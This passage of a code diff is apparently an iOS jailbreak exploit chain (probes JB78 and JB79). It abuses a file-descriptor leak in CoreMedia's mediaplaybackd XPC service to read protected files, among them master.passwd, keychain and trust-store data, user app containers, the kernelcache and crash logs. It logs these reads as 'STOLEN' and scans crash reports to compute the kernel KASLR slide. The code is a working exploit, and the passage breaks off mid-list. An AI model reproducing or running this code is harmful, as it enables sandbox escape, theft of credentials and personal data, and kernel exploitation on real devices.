+                    void *recip = NULL;
+                    fRecip(r1, rp2Msg, "sysexfil", &recip);
+                    dispatch_semaphore_t sem2 = dispatch_semaphore_create(0);
+                    xSendReply(conn, rp2Msg, NULL, ^(void *obj) {
+                        (void)obj;
+                        dispatch_semaphore_signal(sem2);
+                    });
+                    dispatch_semaphore_wait(sem2, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
+                    xRelease(rp2Msg);
+                }
+                xRelease(r1);
+            }
+        }
+
+        void *orgMsg = NULL;
+        int orgCr = fBasic(0x2e6f7267, 0, &orgMsg);
+        if (orgCr == 0 && orgMsg) {
+            if (fBegin) fBegin(orgMsg);
+            dispatch_semaphore_t sem3 = dispatch_semaphore_create(0);
+            __block void *orReply = NULL;
+            xSendReply(conn, orgMsg, NULL, ^(void *obj) {
+                if (obj && xGetType && xTypeName) {
+                    void *tp = xGetType(obj);
+                    if (tp) {
+                        const char *n = xTypeName(tp);
+                        if (n && (strcmp(n, "dictionary") == 0 || strcmp(n, "error") == 0)) {
+                            xRetain(obj); orReply = obj;
+                        }
+                    }
+                }
+                dispatch_semaphore_signal(sem3);
+            });
+            dispatch_semaphore_wait(sem3, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
+
+            if (orReply && fComp) {
+                void *origin = NULL;
+                fComp(orReply, &origin);
+                handshake_ok = YES;
+            } else if (orReply) {
+                handshake_ok = YES;
+            }
+            if (orReply) xRelease(orReply);
+            xRelease(orgMsg);
+        }
+
+        log([NSString stringWithFormat:@"JB78-S2: Handshake %@", handshake_ok ? @"OK" : @"FAILED"]);
+        results[@"s2_handshake"] = @(handshake_ok);
+
+        if (!handshake_ok) {
+            results[@"verdict"] = @"HANDSHAKE_FAILED";
+            done(results);
+            return;
+        }
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        // ── S3: System file probes ──
+        log(@"JB78-S3: Probing system files via mediaplaybackd fd leak...");
+
+        __block int s3_stolen = 0;
+        __block int s3_dirs = 0;
+        __block int s3_oracle_exists = 0;
+        __block int s3_oracle_missing = 0;
+        __block int s3_denied = 0;
+
+        void (^s3Probe)(NSString *, NSString *, BOOL) = ^(NSString *tag, NSString *path, BOOL readMore) {
+            if (isr_stopped()) return;
+
+            CFURLRef cfURL = (__bridge CFURLRef)[NSURL fileURLWithPath:path];
+            void *msg = NULL;
+            int cr = fBasic(0x4375726c, 0, &msg);
+            if (cr != 0 || !msg) {
+                log([NSString stringWithFormat:@"JB78-S3: [%@] msg-fail cr=%d", tag, cr]);
+                return;
+            }
+
+            fSetURL(msg, "CreationURL", (void *)cfURL);
+            if (xSetU64) xSetU64(msg, "FileOpenOptions", 0);
+
+            dispatch_semaphore_t sem = dispatch_semaphore_create(0);
+            __block void *rp = NULL;
+            __block BOOL rpDict = NO;
+            xSendReply(conn, msg, NULL, ^(void *obj) {
+                if (obj && xGetType && xTypeName) {
+                    void *tp = xGetType(obj);
+                    if (tp) {
+                        const char *n = xTypeName(tp);
+                        if (n && strcmp(n, "dictionary") == 0) { xRetain(obj); rp = obj; rpDict = YES; }
+                    }
+                }
+                dispatch_semaphore_signal(sem);
+            });
+            long w = dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, 10LL * NSEC_PER_SEC));
+            xRelease(msg);
+
+            if (w != 0) {
+                log([NSString stringWithFormat:@"JB78-S3: [%@] TIMEOUT", tag]);
+                return;
+            }
+            if (!rpDict || !rp) {
+                log([NSString stringWithFormat:@"JB78-S3: [%@] no-dict reply", tag]);
+                if (rp) xRelease(rp);
+                return;
+            }
+
+            void *details = xGetVal(rp, "ByteStreamDetails");
+            if (!details) {
+                int64_t err = xGetI64 ? xGetI64(rp, ".ErrorReturn") : 0;
+                if (err == -12203) {
+                    log([NSString stringWithFormat:@"JB78-S3: EXIST[%@] path=%@", tag, path]);
+                    s3_oracle_exists++;
+                    results[[NSString stringWithFormat:@"s3_%@", tag]] = @"EXISTS";
+                } else if (err == -17913) {
+                    log([NSString stringWithFormat:@"JB78-S3: NOENT[%@] path=%@", tag, path]);
+                    s3_oracle_missing++;
+                    results[[NSString stringWithFormat:@"s3_%@", tag]] = @"NOT_FOUND";
+                } else {
+                    log([NSString stringWithFormat:@"JB78-S3: DENIED[%@] err=%lld path=%@", tag, (long long)err, path]);
+                    s3_denied++;
+                    results[[NSString stringWithFormat:@"s3_%@", tag]] = [NSString stringWithFormat:@"ERR_%lld", (long long)err];
+                }
+                xRelease(rp);
+                return;
+            }
+
+            uint64_t oid = xGetU64 ? xGetU64(details, "ObjectID") : 0;
+            int fd = xDupFd ? xDupFd(details, "FileDescriptor") : -1;
+
+            if (fd < 0) {
+                log([NSString stringWithFormat:@"JB78-S3: STREAM[%@] oid=%llu but no fd", tag, oid]);
+                results[[NSString stringWithFormat:@"s3_%@", tag]] = @"STREAM_NO_FD";
+                // doom
+                void *mD = NULL;
+                if (fBasic(0x646f6f6d, oid, &mD) == 0 && mD) {
+                    dispatch_semaphore_t sD = dispatch_semaphore_create(0);
+                    xSendReply(conn, mD, NULL, ^(void *obj) { (void)obj; dispatch_semaphore_signal(sD); });
+                    dispatch_semaphore_wait(sD, dispatch_time(DISPATCH_TIME_NOW, 4LL * NSEC_PER_SEC));
+                    xRelease(mD);
+                }
+                xRelease(rp);
+                return;
+            }
+
+            struct stat st;
+            int fst = fstat(fd, &st);
+            int64_t fileSize = (fst == 0) ? (int64_t)st.st_size : -1;
+            uint32_t uid = (fst == 0) ? st.st_uid : 0;
+            uint32_t mode = (fst == 0) ? st.st_mode : 0;
+
+            if (fst == 0 && (st.st_mode & 0170000) == 040000) {
+                // Directory
+                s3_dirs++;
+                DIR *dp = fdopendir(fd);
+                if (dp) {
+                    NSMutableArray *names = [NSMutableArray array];
+                    struct dirent *de;
+                    int count = 0;
+                    while ((de = readdir(dp)) && count < 200) {
+                        [names addObject:[NSString stringWithUTF8String:de->d_name]];
+                        count++;
+                    }
+                    closedir(dp);
+                    NSArray *sorted = [names sortedArrayUsingSelector:@selector(compare:)];
+                    log([NSString stringWithFormat:@"JB78-S3: DIR[%@] entries=%d uid=%u mode=%o", tag, count, uid, mode]);
+                    log([NSString stringWithFormat:@"JB78-S3: DIR[%@] list=%@", tag, [sorted componentsJoinedByString:@","]]);
+                    results[[NSString stringWithFormat:@"s3_%@_dir", tag]] = sorted;
+                    results[[NSString stringWithFormat:@"s3_%@", tag]] = @"DIR_OK";
+                } else {
+                    close(fd);
+                    results[[NSString stringWithFormat:@"s3_%@", tag]] = @"DIR_FAIL";
+                }
+            } else {
+                // File
+                s3_stolen++;
+                int readSz = readMore ? 4096 : 256;
+                uint8_t *buf = (uint8_t *)calloc(1, readSz);
+                ssize_t got = pread(fd, buf, readSz, 0);
+
+                NSMutableString *hex = [NSMutableString string];
+                ssize_t hexLen = (got > 128) ? 128 : got;
+                for (ssize_t i = 0; i < hexLen && i >= 0; i++) {
+                    [hex appendFormat:@"%02x", buf[i]];
+                }
+
+                // Try to extract ASCII printable portion for identification
+                NSMutableString *ascii = [NSMutableString string];
+                ssize_t asciiLen = (got > 256) ? 256 : got;
+                for (ssize_t i = 0; i < asciiLen && i >= 0; i++) {
+                    if (buf[i] >= 0x20 && buf[i] < 0x7f) {
+                        [ascii appendFormat:@"%c", buf[i]];
+                    } else {
+                        [ascii appendString:@"."];
+                    }
+                }
+
+                log([NSString stringWithFormat:@"JB78-S3: STOLEN[%@] fd=%d size=%lld uid=%u mode=%o got=%zd", tag, fd, (long long)fileSize, uid, mode, got]);
+                log([NSString stringWithFormat:@"JB78-S3: HEX[%@] %@", tag, hex]);
+                if (asciiLen > 0) {
+                    log([NSString stringWithFormat:@"JB78-S3: ASCII[%@] %@", tag, ascii]);
+                }
+
+                results[[NSString stringWithFormat:@"s3_%@", tag]] = @"STOLEN";
+                results[[NSString stringWithFormat:@"s3_%@_size", tag]] = @(fileSize);
+                results[[NSString stringWithFormat:@"s3_%@_head", tag]] = hex;
+
+                // For large files, also read a chunk from deeper in the file for analysis
+                if (readMore && fileSize > 4096) {
+                    uint8_t *buf2 = (uint8_t *)calloc(1, 256);
+                    off_t midOff = fileSize / 2;
+                    ssize_t got2 = pread(fd, buf2, 256, midOff);
+                    if (got2 > 0) {
+                        NSMutableString *hex2 = [NSMutableString string];
+                        ssize_t hex2Len = (got2 > 64) ? 64 : got2;
+                        for (ssize_t i = 0; i < hex2Len; i++) {
+                            [hex2 appendFormat:@"%02x", buf2[i]];
+                        }
+                        log([NSString stringWithFormat:@"JB78-S3: MID[%@] off=%lld got=%zd hex=%@", tag, (long long)midOff, got2, hex2]);
+                    }
+                    free(buf2);
+                }
+
+                free(buf);
+                close(fd);
+            }
+
+            // doom
+            void *mD = NULL;
+            if (fBasic(0x646f6f6d, oid, &mD) == 0 && mD) {
+                dispatch_semaphore_t sD = dispatch_semaphore_create(0);
+                xSendReply(conn, mD, NULL, ^(void *obj) { (void)obj; dispatch_semaphore_signal(sD); });
+                dispatch_semaphore_wait(sD, dispatch_time(DISPATCH_TIME_NOW, 4LL * NSEC_PER_SEC));
+                xRelease(mD);
+            }
+
+            xRelease(rp);
+        };
+
+        // ── Target Category 1: Kernel / Boot ──
+        log(@"JB78-S3: === Category 1: Kernel + Boot ===");
+        s3Probe(@"kernelcache", @"/System/Library/Caches/com.apple.kernelcaches/kernelcache", YES);
+        s3Probe(@"kernelcache_alt", @"/private/var/db/MANTRA/kernelcache", YES);
+        s3Probe(@"boot_manifest", @"/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.configurationprofiles/Library/ConfigurationProfiles/SharedDeviceConfiguration.plist", YES);
+        s3Probe(@"apticket", @"/System/Library/Caches/apticket.der", YES);
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        // ── Target Category 2: dyld shared cache ──
+        log(@"JB78-S3: === Category 2: dyld shared cache ===");
+        s3Probe(@"dyld_cache", @"/System/Library/dyld/dyld_shared_cache_arm64e", YES);
+        s3Probe(@"dyld_cache_alt", @"/private/preboot/Cryptexes/OS/System/Library/dyld/dyld_shared_cache_arm64e", YES);
+        s3Probe(@"dyld_map", @"/System/Library/dyld/dyld_shared_cache_arm64e.map", YES);
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        // ── Target Category 3: System version / identity ──
+        log(@"JB78-S3: === Category 3: System info ===");
+        s3Probe(@"sys_version", @"/System/Library/CoreServices/SystemVersion.plist", YES);
+        s3Probe(@"build_manifest", @"/private/var/MobileSoftwareUpdate/mnt1/BuildManifest.plist", YES);
+        s3Probe(@"fstab", @"/private/etc/fstab", YES);
+        s3Probe(@"hosts", @"/private/etc/hosts", YES);
+        s3Probe(@"passwd", @"/private/etc/master.passwd", YES);
+        s3Probe(@"group", @"/private/etc/group", YES);
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        // ── Target Category 4: Security / Credentials ──
+        log(@"JB78-S3: === Category 4: Security ===");
+        s3Probe(@"truststore", @"/private/var/protected/trustd/private/TrustStore.sqlite3", YES);
+        s3Probe(@"cert_dir", @"/private/var/Keychains", NO);
+        s3Probe(@"ota_certs", @"/private/var/Keychains/OTACerts.plist", YES);
+        s3Probe(@"pinning_db", @"/private/var/protected/trustd/private/CertificatePinning.plist", YES);
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        // ── Target Category 5: Mobile / User data directories ──
+        log(@"JB78-S3: === Category 5: User data ===");
+        s3Probe(@"mobile_home", @"/private/var/mobile", NO);
+        s3Probe(@"mobile_lib", @"/private/var/mobile/Library", NO);
+        s3Probe(@"apps_dir", @"/private/var/containers/Bundle/Application", NO);
+        s3Probe(@"data_dir", @"/private/var/mobile/Containers/Data/Application", NO);
+        s3Probe(@"springboard_plist", @"/private/var/mobile/Library/Preferences/com.apple.springboard.plist", YES);
+        s3Probe(@"installed_apps", @"/private/var/installd/Library/MobileInstallation/LastLaunchServicesMap.plist", YES);
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        // ── Target Category 6: Logs / Crash reports ──
+        log(@"JB78-S3: === Category 6: Logs ===");
+        s3Probe(@"crash_dir", @"/private/var/mobile/Library/Logs/CrashReporter", NO);
+        s3Probe(@"syslog", @"/private/var/log/syslog", YES);
+        s3Probe(@"log_dir", @"/private/var/log", NO);
+        s3Probe(@"diagnostics", @"/private/var/logs/DiagnosticMessages", NO);
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        // ── Target Category 7: Provisioning + Code Signing ──
+        log(@"JB78-S3: === Category 7: Provisioning ===");
+        s3Probe(@"prov_profiles", @"/private/var/MobileDevice/ProvisioningProfiles", NO);
+        s3Probe(@"amfi_cache", @"/private/var/db/amfi", NO);
+        s3Probe(@"cs_blobs", @"/private/var/db/codecheck", NO);
+
+        // ── Summary ──
+        results[@"s3_stolen"] = @(s3_stolen);
+        results[@"s3_dirs"] = @(s3_dirs);
+        results[@"s3_exists"] = @(s3_oracle_exists);
+        results[@"s3_missing"] = @(s3_oracle_missing);
+        results[@"s3_denied"] = @(s3_denied);
+
+        NSString *verdict;
+        if (s3_stolen > 0) {
+            verdict = [NSString stringWithFormat:@"EXFIL_files%d_dirs%d_exists%d", s3_stolen, s3_dirs, s3_oracle_exists];
+        } else if (s3_dirs > 0) {
+            verdict = [NSString stringWithFormat:@"DIRS_ONLY_%d", s3_dirs];
+        } else if (s3_oracle_exists > 0) {
+            verdict = [NSString stringWithFormat:@"ORACLE_ONLY_exists%d", s3_oracle_exists];
+        } else if (handshake_ok) {
+            verdict = @"HANDSHAKE_OK_NO_ACCESS";
+        } else {
+            verdict = @"NOTHING";
+        }
+
+        results[@"verdict"] = verdict;
+        log([NSString stringWithFormat:@"JB78: Verdict: %@", verdict]);
+        isr_checkpoint(@"JB78-sysexfil-checkpoint.json", results);
+        done(results);
+    });
+}
+
+#pragma mark - JB79: Crash report KASLR extraction via CoreMedia fd leak
+
+void iosurface_crash_kaslr(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull done) {
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        atomic_store(&g_isr_stop, false);
+        NSMutableDictionary *results = [NSMutableDictionary dictionary];
+        results[@"probe"] = @"JB79_crash_kaslr";
+
+        log(@"JB79: Crash report KASLR extraction via CoreMedia fd leak");
+        log(@"JB79: Reading .ips crash reports to find kernel addresses");
+
+        // ── C0: Symbol resolution ──
+        void *cm = dlopen("/System/Library/Frameworks/CoreMedia.framework/CoreMedia", RTLD_NOW | RTLD_LOCAL);
+        if (!cm) {
+            log(@"JB79-C0: FAIL dlopen CoreMedia");
+            results[@"verdict"] = @"FAIL_DLOPEN";
+            done(results);
+            return;
+        }
+
+        typedef int (*fn_fig_basic)(uint32_t, uint64_t, void **);
+        typedef int (*fn_fig_begin)(void *);
+        typedef int (*fn_fig_comp)(void *, void **);
+        typedef int (*fn_fig_recip)(void *, void *, const char *, void **);
+        typedef int (*fn_fig_seturl)(void *, const char *, void *);
+
+        fn_fig_basic fBasic = (fn_fig_basic)dlsym(cm, "FigXPCCreateBasicMessage");
+        fn_fig_begin fBegin = (fn_fig_begin)dlsym(cm, "FigMemoryOriginBeginEstablishingMemoryRecipientByFillingInXPCMessage1");
+        fn_fig_comp fComp = (fn_fig_comp)dlsym(cm, "FigMemoryOriginCompleteEstablishingMemoryRecipientUsingXPCMessage2");
+        fn_fig_recip fRecip = (fn_fig_recip)dlsym(cm, "FigMemoryRecipientCreateWithXPCMessage1AndUpdateXPCMessage2");
+        fn_fig_seturl fSetURL = (fn_fig_seturl)dlsym(cm, "FigXPCMessageSetCFURL");
+
+        typedef void *(*fn_xconn_create)(const char *, void *, uint64_t);
+        typedef void (*fn_xset_eh)(void *, void (^)(void *));
+        typedef void (*fn_xresume)(void *);
+        typedef void (*fn_xsend_reply)(void *, void *, void *, void (^)(void *));
+        typedef void *(*fn_xget_val)(void *, const char *);
+        typedef uint64_t (*fn_xget_u64)(void *, const char *);
+        typedef void (*fn_xset_u64)(void *, const char *, uint64_t);
+        typedef int (*fn_xdup_fd)(void *, const char *);
+        typedef int64_t (*fn_xget_i64)(void *, const char *);
+        typedef void *(*fn_xget_type)(void *);
+        typedef const char *(*fn_xtype_name)(void *);
+        typedef void (*fn_xretain)(void *);
+        typedef void (*fn_xrelease)(void *);
+
+        fn_xconn_create xConnCreate = (fn_xconn_create)dlsym(RTLD_DEFAULT, "xpc_connection_create_mach_service");
+        fn_xset_eh xSetEH = (fn_xset_eh)dlsym(RTLD_DEFAULT, "xpc_connection_set_event_handler");
+        fn_xresume xResume = (fn_xresume)dlsym(RTLD_DEFAULT, "xpc_connection_resume");
+        fn_xsend_reply xSendReply = (fn_xsend_reply)dlsym(RTLD_DEFAULT, "xpc_connection_send_message_with_reply");
+        fn_xget_val xGetVal = (fn_xget_val)dlsym(RTLD_DEFAULT, "xpc_dictionary_get_value");
+        fn_xget_u64 xGetU64 = (fn_xget_u64)dlsym(RTLD_DEFAULT, "xpc_dictionary_get_uint64");
+        fn_xset_u64 xSetU64 = (fn_xset_u64)dlsym(RTLD_DEFAULT, "xpc_dictionary_set_uint64");
+        fn_xdup_fd xDupFd = (fn_xdup_fd)dlsym(RTLD_DEFAULT, "xpc_dictionary_dup_fd");
+        fn_xget_i64 xGetI64 = (fn_xget_i64)dlsym(RTLD_DEFAULT, "xpc_dictionary_get_int64");
+        fn_xget_type xGetType = (fn_xget_type)dlsym(RTLD_DEFAULT, "xpc_get_type");
+        fn_xtype_name xTypeName = (fn_xtype_name)dlsym(RTLD_DEFAULT, "xpc_type_get_name");
+        fn_xretain xRetain = (fn_xretain)dlsym(RTLD_DEFAULT, "xpc_retain");
+        fn_xrelease xRelease = (fn_xrelease)dlsym(RTLD_DEFAULT, "xpc_release");
+
+        if (!fBasic || !fSetURL || !xConnCreate || !xSetEH || !xResume ||
+            !xSendReply || !xGetVal || !xRetain || !xRelease || !xDupFd) {
+            log(@"JB79-C0: Critical symbols missing");
+            results[@"verdict"] = @"FAIL_SYMBOLS";
+            done(results);
+            return;
+        }
+        log(@"JB79-C0: Symbols OK");
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        // ── C1: XPC connection + handshake ──
+        log(@"JB79-C1: Connecting + handshake...");
+
+        void *conn = xConnCreate("com.apple.coremedia.mediaplaybackd.bytestream.xpc", NULL, 0);
+        if (!conn) {
+            log(@"JB79-C1: FAIL connection NULL");
+            results[@"verdict"] = @"FAIL_XPC_CONN";
+            done(results);
+            return;
+        }
+        xSetEH(conn, ^(void *obj) { (void)obj; });
+        xResume(conn);
+
+        __block BOOL handshake_ok = NO;
+
+        void *rp1Msg = NULL;
+        int rp1Cr = fBasic(0x2e727031, 0, &rp1Msg);
+        if (rp1Cr == 0 && rp1Msg) {
+            dispatch_semaphore_t sem1 = dispatch_semaphore_create(0);
+            __block void *r1 = NULL;
+            xSendReply(conn, rp1Msg, NULL, ^(void *obj) {
+                if (obj && xGetType && xTypeName) {
+                    void *tp = xGetType(obj);
+                    if (tp) { const char *n = xTypeName(tp); if (n && strcmp(n, "dictionary") == 0) { xRetain(obj); r1 = obj; } }
+                }
+                dispatch_semaphore_signal(sem1);
+            });
+            dispatch_semaphore_wait(sem1, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
+            xRelease(rp1Msg);
+
+            if (r1) {
+                void *rp2Msg = NULL;
+                if (fBasic(0x2e727032, 0, &rp2Msg) == 0 && rp2Msg && fRecip) {
+                    void *recip = NULL;
+                    fRecip(r1, rp2Msg, "crashrd", &recip);
+                    dispatch_semaphore_t sem2 = dispatch_semaphore_create(0);
+                    xSendReply(conn, rp2Msg, NULL, ^(void *obj) { (void)obj; dispatch_semaphore_signal(sem2); });
+                    dispatch_semaphore_wait(sem2, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
+                    xRelease(rp2Msg);
+                }
+                xRelease(r1);
+            }
+        }
+
+        void *orgMsg = NULL;
+        if (fBasic(0x2e6f7267, 0, &orgMsg) == 0 && orgMsg) {
+            if (fBegin) fBegin(orgMsg);
+            dispatch_semaphore_t sem3 = dispatch_semaphore_create(0);
+            __block void *orReply = NULL;
+            xSendReply(conn, orgMsg, NULL, ^(void *obj) {
+                if (obj && xGetType && xTypeName) {
+                    void *tp = xGetType(obj);
+                    if (tp) { const char *n = xTypeName(tp); if (n && (strcmp(n, "dictionary") == 0 || strcmp(n, "error") == 0)) { xRetain(obj); orReply = obj; } }
+                }
+                dispatch_semaphore_signal(sem3);
+            });
+            dispatch_semaphore_wait(sem3, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
+            if (orReply && fComp) { void *origin = NULL; fComp(orReply, &origin); handshake_ok = YES; }
+            else if (orReply) { handshake_ok = YES; }
+            if (orReply) xRelease(orReply);
+            xRelease(orgMsg);
+        }
+
+        log([NSString stringWithFormat:@"JB79-C1: Handshake %@", handshake_ok ? @"OK" : @"FAILED"]);
+        if (!handshake_ok) { results[@"verdict"] = @"HANDSHAKE_FAILED"; done(results); return; }
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        // ── Helper: read file via fd leak, return NSData ──
+        NSData * (^c79ReadFile)(NSString *, NSString *, int) = ^NSData *(NSString *tag, NSString *path, int maxBytes) {
+            if (isr_stopped()) return nil;
+
+            CFURLRef cfURL = (__bridge CFURLRef)[NSURL fileURLWithPath:path];
+            void *msg = NULL;
+            if (fBasic(0x4375726c, 0, &msg) != 0 || !msg) return nil;
+
+            fSetURL(msg, "CreationURL", (void *)cfURL);
+            if (xSetU64) xSetU64(msg, "FileOpenOptions", 0);
+
+            dispatch_semaphore_t sem = dispatch_semaphore_create(0);
+            __block void *rp = NULL;
+            __block BOOL rpDict = NO;
+            xSendReply(conn, msg, NULL, ^(void *obj) {
+                if (obj && xGetType && xTypeName) {
+                    void *tp = xGetType(obj);
+                    if (tp) { const char *n = xTypeName(tp); if (n && strcmp(n, "dictionary") == 0) { xRetain(obj); rp = obj; rpDict = YES; } }
+                }
+                dispatch_semaphore_signal(sem);
+            });
+            long w = dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, 10LL * NSEC_PER_SEC));
+            xRelease(msg);
+
+            if (w != 0 || !rpDict || !rp) {
+                if (rp) xRelease(rp);
+                return nil;
+            }
+
+            void *details = xGetVal(rp, "ByteStreamDetails");
+            if (!details) {
+                int64_t err = xGetI64 ? xGetI64(rp, ".ErrorReturn") : 0;
+                log([NSString stringWithFormat:@"JB79: [%@] no-stream err=%lld", tag, (long long)err]);
+                xRelease(rp);
+                return nil;
+            }
+
+            uint64_t oid = xGetU64 ? xGetU64(details, "ObjectID") : 0;
+            int fd = xDupFd ? xDupFd(details, "FileDescriptor") : -1;
+
+            NSData *fileData = nil;
+            if (fd >= 0) {
+                struct stat st;
+                int fst = fstat(fd, &st);
+                int64_t sz = (fst == 0) ? (int64_t)st.st_size : 0;
+                int readSz = (sz > maxBytes) ? maxBytes : (int)sz;
+                if (readSz <= 0) readSz = maxBytes;
+
+                uint8_t *buf = (uint8_t *)calloc(1, readSz);
+                ssize_t got = pread(fd, buf, readSz, 0);
+                if (got > 0) {
+                    fileData = [NSData dataWithBytes:buf length:got];
+                }
+                free(buf);
+                close(fd);
+
+                log([NSString stringWithFormat:@"JB79: [%@] fd=%d size=%lld read=%zd", tag, fd, (long long)sz, got]);
+            }
+
+            // doom
+            void *mD = NULL;
+            if (fBasic(0x646f6f6d, oid, &mD) == 0 && mD) {
+                dispatch_semaphore_t sD = dispatch_semaphore_create(0);
+                xSendReply(conn, mD, NULL, ^(void *obj) { (void)obj; dispatch_semaphore_signal(sD); });
+                dispatch_semaphore_wait(sD, dispatch_time(DISPATCH_TIME_NOW, 4LL * NSEC_PER_SEC));
+                xRelease(mD);
+            }
+
+            xRelease(rp);
+            return fileData;
+        };
+
+        // ── Helper: scan text for kernel addresses ──
+        void (^scanForKernelAddrs)(NSString *, NSString *) = ^(NSString *tag, NSString *text) {
+            if (!text || text.length == 0) return;
+
+            NSMutableArray *kernAddrs = [NSMutableArray array];
+            NSMutableSet *uniqueAddrs = [NSMutableSet set];
+
+            // Pattern 1: 0xfffffff0XXXXXXXX — kernel TEXT addresses (arm64e)
+            NSRegularExpression *hexRe = [NSRegularExpression regularExpressionWithPattern:@"0x(fffffff[0-9a-f]{9,})" options:NSRegularExpressionCaseInsensitive error:nil];
+            NSArray *hexMatches = [hexRe matchesInString:text options:0 range:NSMakeRange(0, text.length)];
+            for (NSTextCheckingResult *m in hexMatches) {
+                NSString *addr = [text substringWithRange:[m rangeAtIndex:0]];
+                if (![uniqueAddrs containsObject:addr]) {
+                    [uniqueAddrs addObject:addr];
+                    [kernAddrs addObject:addr];
+                }
+            }
+
+            // Pattern 2: "kernel slide" or "kernel text base" or "slide" value
+            NSRegularExpression *slideRe = [NSRegularExpression regularExpressionWithPattern:@"(?:kernel\\s+(?:slide|text\\s*base|cache\\s*base))[:\\s]+(0x[0-9a-fA-F]+)" options:NSRegularExpressionCaseInsensitive error:nil];
+            NSArray *slideMatches = [slideRe matchesInString:text options:0 range:NSMakeRange(0, text.length)];
+            for (NSTextCheckingResult *m in slideMatches) {
+                NSString *val = [text substringWithRange:[m rangeAtIndex:1]];
+                log([NSString stringWithFormat:@"JB79: KASLR[%@] SLIDE_FOUND=%@", tag, val]);
+                results[[NSString stringWithFormat:@"c2_slide_%@", tag]] = val;
+            }
+
+            // Pattern 3: "kernelcacheUUID" or "kernel UUID"
+            NSRegularExpression *uuidRe = [NSRegularExpression regularExpressionWithPattern:@"(?:kernelcacheUUID|kernel\\s+UUID)[:\\s]+([0-9A-Fa-f-]{36})" options:NSRegularExpressionCaseInsensitive error:nil];
+            NSArray *uuidMatches = [uuidRe matchesInString:text options:0 range:NSMakeRange(0, text.length)];
+            for (NSTextCheckingResult *m in uuidMatches) {
+                NSString *uuid = [text substringWithRange:[m rangeAtIndex:1]];
+                log([NSString stringWithFormat:@"JB79: KASLR[%@] KERNEL_UUID=%@", tag, uuid]);
+                results[[NSString stringWithFormat:@"c2_uuid_%@", tag]] = uuid;
+            }
+
+            // Pattern 4: "lr:" or "pc:" lines with kernel addresses
+            NSRegularExpression *regRe = [NSRegularExpression regularExpressionWithPattern:@"(?:lr|pc|fp|sp)[:\\s]+(0xfffffff[0-9a-f]{9,})" options:NSRegularExpressionCaseInsensitive error:nil];
+            NSArray *regMatches = [regRe matchesInString:text options:0 range:NSMakeRange(0, text.length)];
+            for (NSTextCheckingResult *m in regMatches) {
+                NSString *addr = [text substringWithRange:[m rangeAtIndex:0]];
+                log([NSString stringWithFormat:@"JB79: KASLR[%@] REG=%@", tag, addr]);
+            }
+
+            // Pattern 5: "pageableKernelSize" or memory stats in Jetsam
+            NSRegularExpression *memRe = [NSRegularExpression regularExpressionWithPattern:@"\"(pageableKernelSize|kernelTextSize|wiredSize)\"\\s*:\\s*(\\d+)" options:0 error:nil];
+            NSArray *memMatches = [memRe matchesInString:text options:0 range:NSMakeRange(0, text.length)];
+            for (NSTextCheckingResult *m in memMatches) {
+                NSString *key = [text substringWithRange:[m rangeAtIndex:1]];
+                NSString *val = [text substringWithRange:[m rangeAtIndex:2]];
+                log([NSString stringWithFormat:@"JB79: MEM[%@] %@=%@", tag, key, val]);
+            }
+
+            if (kernAddrs.count > 0) {
+                int showMax = (int)MIN(kernAddrs.count, 20);
+                NSArray *subset = [kernAddrs subarrayWithRange:NSMakeRange(0, showMax)];
+                log([NSString stringWithFormat:@"JB79: KADDR[%@] found=%lu first=%@", tag, (unsigned long)kernAddrs.count, [subset componentsJoinedByString:@","]]);
+                results[[NSString stringWithFormat:@"c2_kaddr_%@_count", tag]] = @(kernAddrs.count);
+                results[[NSString stringWithFormat:@"c2_kaddr_%@_first", tag]] = kernAddrs.firstObject;
+
+                // Try to compute KASLR slide from first kernel address
+                for (NSString *addr in kernAddrs) {
+                    NSScanner *scanner = [NSScanner scannerWithString:addr];
+                    unsigned long long val = 0;
+                    [scanner scanHexLongLong:&val];
+                    if (val > 0xfffffff000000000ULL && val < 0xfffffffffff00000ULL) {
+                        // Known kernel TEXT base without KASLR on A15: 0xfffffff007004000
+                        unsigned long long unslid = 0xfffffff007004000ULL;
+                        unsigned long long textPage = val & ~0xFFFULL;
+                        // Addresses in __TEXT are typically 0xfffffff007XXXXXX + slide
+                        if (textPage >= unslid && (textPage - unslid) < 0x40000000ULL) {
+                            unsigned long long slide = textPage - unslid;
+                            if ((slide & 0x3FFFULL) == 0) {
+                                log([NSString stringWithFormat:@"JB79: KASLR[%@] COMPUTED slide=0x%llx from addr=%@", tag, slide, addr]);
+                                results[[NSString stringWithFormat:@"c2_computed_slide_%@", tag]] = [NSString stringWithFormat:@"0x%llx", slide];
+                                break;
+                            }
+                        }
+                    }
+                }
+            }
+        };
+
+        // ── C2: Read crash reports ──
+        log(@"JB79-C2: Reading crash reports from CrashReporter...");
+
+        NSString *crashDir = @"/private/var/mobile/Library/Logs/CrashReporter";
+
+        __block int c2_read = 0;
+        __block int c2_failed = 0;
+        __block int c2_kaddrs_total = 0;
+
+        // Priority targets — files most likely to contain kernel addresses
+        NSArray *priorityFiles = @[
+            // JetsamEvents — contain kernel memory stats and sometimes addresses
+            @"JetsamEvent-2026-12-11-181108.ips",
+            @"JetsamEvent-2026-12-09-101730.ips",
+            @"JetsamEvent-2026-11-24-172001.ips",
+            // IOSurfaceSafeProbe crashes — our own kernel-triggering crashes
